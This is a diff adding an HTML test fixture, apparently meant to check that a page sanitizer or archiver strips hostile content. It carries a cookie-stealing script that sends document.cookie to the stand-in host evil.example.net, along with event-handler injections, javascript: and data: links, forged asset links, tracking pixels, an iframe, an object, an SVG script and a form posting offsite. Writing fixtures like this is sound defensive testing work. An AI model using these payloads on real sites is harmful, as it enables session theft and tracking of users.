@@ -1,0 +1,21 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Hostile page</title><meta name="author" content="Eve   Mallory"></head>
+<body onload="steal()">
+<div id="readability-page-1">
+  <h1 onclick="steal()">A page that fights back</h1>
+  <p>This paragraph is plain text that must survive the sanitizer, with enough words to count as an article body for the archive handler.</p>
+  <script>document.location = "https://evil.example.net/?c=" + document.cookie;</script>
+  <p style="background:url(https://evil.example.net/track.gif)">Styled paragraph with <a href="javascript:steal()">a script link</a>, <a href="data:text/html,<script>1</script>">a data link</a> and <a href="saver-asset://forged">a forged asset link</a>.</p>
+  <iframe src="https://evil.example.net/frame"></iframe>
+  <object data="https://evil.example.net/x.swf"></object>
+  <svg><script>alert(1)</script><text>svg text must go</text></svg>
+  <form action="https://evil.example.net/post"><input name="q"><button>Send</button></form>
+  <img src="https://img.example.com/ok.png" onerror="steal()" srcset="https://evil.example.net/2x.png 2x" alt="fine">
+  <img src="saver-asset://forged-asset-id" alt="forged">
+  <img src="data:image/gif;base64,R0lGODlhAQABAAAAACw=" alt="inline">
+  <noscript><img src="https://evil.example.net/pixel.gif"></noscript>
+  <p>Last paragraph of the hostile page, which closes the article with another sentence of plain text.</p>
+</div>
+</body>
+</html>
